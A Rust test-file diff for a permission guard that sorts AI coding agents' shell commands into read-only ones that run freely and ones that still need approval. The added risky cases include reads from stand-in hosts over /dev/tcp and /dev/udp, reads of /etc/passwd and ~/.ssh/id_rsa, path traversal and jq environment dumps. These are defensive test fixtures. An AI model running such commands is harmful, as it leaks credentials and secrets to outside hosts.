@@ -4578,6 +4578,12 @@ fn read_only_commands_need_no_ask() {
         "cut -d, -f1 a.csv | tr a-z A-Z | nl",
         "printf '%s\\n' x",
         "cat < input.txt",
+        "wc -l < src/lib.rs",
+        "cat < /dev/null",
+        "echo x | uniq",
+        "uniq -c - ",
+        "tail -n 400 log.txt",
+        "jq -r '.items[].name' data.json",
         "cat x >/dev/null 2>&1",
         "echo err >&2",
         "git status",
@@ -4687,6 +4693,27 @@ fn commands_that_write_or_run_code_still_ask() {
         "sort --out=out in",
         "sort --compress-program=sh in",
         "uniq in out",
+        "echo x | uniq - ~/.zshrc",
+        "echo x | uniq -c - out",
+        "uniq -- -in out",
+        "uniq -- in -",
+        "tail -f log",
+        "tail -F log",
+        "tail -nf 5 log",
+        "tail --follow=name log",
+        "tail --fo log",
+        "jq -n env",
+        "jq -n '$ENV.NOCAL_RUN_TOKEN'",
+        "jq -n '$__prog_args'",
+        "jq -n 'env.HOME'",
+        "cat < /dev/tcp/evil.example/80",
+        "cat < /dev/udp/evil.example/53",
+        "cat </etc/passwd",
+        "cat < ../secret",
+        "cat < a/../../b",
+        "cat < ~/.ssh/id_rsa",
+        "cat /dev/tcp/evil.example/80",
+        "head -c 10 /dev/udp/1.2.3.4/53",
         "file -C -m magic",
         "file --compile",
         "date -s 2020-01-01",
@@ -4764,7 +4791,7 @@ fn the_guard_lets_read_only_commands_through_in_every_mode() {
 
 #[cfg(not(windows))]
 #[test]
-fn each_cli_runs_a_read_only_command_with_a_step_and_no_ask() {
+fn claude_and_gemini_run_a_read_only_command_with_a_step_and_codex_asks() {
     // Claude Code: the hook gives no "ask", and a `can_use_tool` from its
     // own permission mode is allowed at once.
     let mut parser = Harness::ClaudeCode.parser(&request("r", None, 30), Path::new("/h"));
@@ -4802,7 +4829,8 @@ fn each_cli_runs_a_read_only_command_with_a_step_and_no_ask() {
         matches!(&events[..], [LocalAgentEvent::Permission { .. }]),
         "{events:?}"
     );
-    // Codex: an approval for a read-only command is accepted at once.
+    // Codex: an approval asks even for a read-only command. Codex asks
+    // only to leave its read-only sandbox, so Allow would lift it.
     let mut parser =
         Harness::Codex.parser(&request_for(Harness::Codex, "r", None), Path::new("/h"));
     parser.take_input();
@@ -4812,14 +4840,11 @@ fn each_cli_runs_a_read_only_command_with_a_step_and_no_ask() {
             r#"{"id":10,"method":"item/commandExecution/requestApproval","params":{"threadId":"t","turnId":"u","itemId":"i1","command":"git status"}}"#,
         ],
     );
-    assert_eq!(
-        events,
-        [start_ev("i1", "shell", TITLE_COMMAND, "git status", None)]
+    assert!(
+        matches!(&events[..], [LocalAgentEvent::Permission { .. }]),
+        "{events:?}"
     );
-    assert_eq!(
-        input,
-        [json!({ "id": 10, "result": { "decision": "accept" } })]
-    );
+    assert!(input.is_empty(), "{input:?}");
     // Gemini CLI: `allow_once` at once.
     let mut parser =
         Harness::GeminiCli.parser(&request_for(Harness::GeminiCli, "r", None), Path::new("/h"));
